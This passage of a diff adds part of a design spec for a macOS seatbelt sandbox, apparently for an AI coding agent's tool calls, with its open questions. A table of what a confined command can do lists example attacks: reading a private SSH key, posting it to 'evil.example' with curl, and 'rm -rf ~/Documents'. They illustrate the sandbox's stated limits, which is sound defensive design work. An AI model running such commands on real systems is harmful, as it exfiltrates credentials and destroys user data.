+`/var/folders/…`, and passing that unresolved form would have produced a policy under which
+`$TMPDIR` is not writable (§3.1).
+
+**The label** (`confined.label()`):
+
+```
+partial (macos-seatbelt): file writes confined to 2 roots; reads unrestricted; network
+uncontrolled; hard links out of a writable root are not blocked
+```
+
+**What the confined command can and cannot do**, concretely:
+
+| Action | Outcome |
+|---|---|
+| `cargo` writes `/Users/dev/proj/target/**` | allowed |
+| `cargo` writes `$TMPDIR/cargo-install…` | allowed |
+| `cargo` writes `~/.cargo/registry/**` on a cold cache | **denied** — §7's composition note |
+| `rm -rf ~/Documents` | denied |
+| `cat ~/.ssh/id_ed25519` | **allowed** — reads are unrestricted (§3.3) |
+| `curl -X POST https://evil.example --data-binary @~/.ssh/id_ed25519` | **allowed** — network is uncontrolled (§3.4) |
+| `echo done > /dev/null` | allowed (§4.2) |
+| write through a pre-existing hard link in `target/` to a file outside | **allowed** — the caveat (§5.2) |
+
+The last three rows are why the label says `partial` and why the vocabulary markers are printed
+on every line. A sandbox that stops `rm -rf ~` while permitting the exfiltration on row six is
+a genuinely useful thing and a genuinely limited one, and both halves of that sentence are in
+the type system.
+
+On Linux the same call returns `argv == command` and:
+
+```
+unenforced (linux): no sandbox backend is implemented for this platform; the command ran
+with the full authority of the invoking user
+```
+
+---
+
+## 10. Open questions
+
+**Q1 — `sandbox-exec` is deprecated; there is no supported replacement for this use.**
+Apple's man page has said `DEPRECATED` since 2017 and points to App Sandbox, which requires
+entitlements and applies to bundled apps — not to confining an arbitrary child process. Every
+macOS harness in `reports/` uses it anyway. Nothing to decide today; the risk is that a future
+macOS removes it, and the mitigation is that §8's layer-2 tests fail loudly rather than
+degrading. Worth a human deciding whether that risk is acceptable for a v1 cut-line item.
+
+**Q2 — Missing writable roots are rejected rather than pre-created or tolerated.**
+Codex carries `missing_path_behavior` per entry. This spec rejects at construction (§3.1)
+because canonicalizing a non-existent path reintroduces the symlink bug. If `core` turns out to
+want a not-yet-created output directory writable, the extension is a variant on `PolicyError`'s
+sibling — canonicalize the longest existing ancestor, then append the remainder lexically after
+rejecting `.`/`..` components. Deliberately not built on speculation.
+
+**Q3 — Non-UTF-8 paths are unrepresentable.** The seam takes and returns `Vec<String>`, so a
+root or a command argument that is not valid UTF-8 cannot pass through. `OsString` would be more
+correct and would infect the whole seam, including `core`'s event serialization, where a
+non-UTF-8 path is a problem anyway (design.md 3.1 stores JSON). Flagged rather than solved; the
+practical exposure is a repository checked out under a path with invalid bytes.
+
+**Q4 — Should `read_only()` be reachable at all in v1?**
+It is the natural policy for a `read`/`grep`/`glob` tool call, and it costs nothing here. But
+design.md 2.5's v1 policy is an interactive allowlist over `bash`, so whether `core` ever
+constructs a read-only policy is `core`'s call. Named so it is a decision rather than a leftover.
+
+**Q5 — The `Full` variant exists but nothing constructs it.**
+§5.2 argues this is the loudest available honesty. The alternative reading is that a variant no
+code path produces is dead weight and should be deleted until a backend earns it. Left in on the
+grounds that the vocabulary should be able to express the goal state, but it is a judgment call
+and Task 4's `no_backend_reports_full` test is what keeps it honest either way.
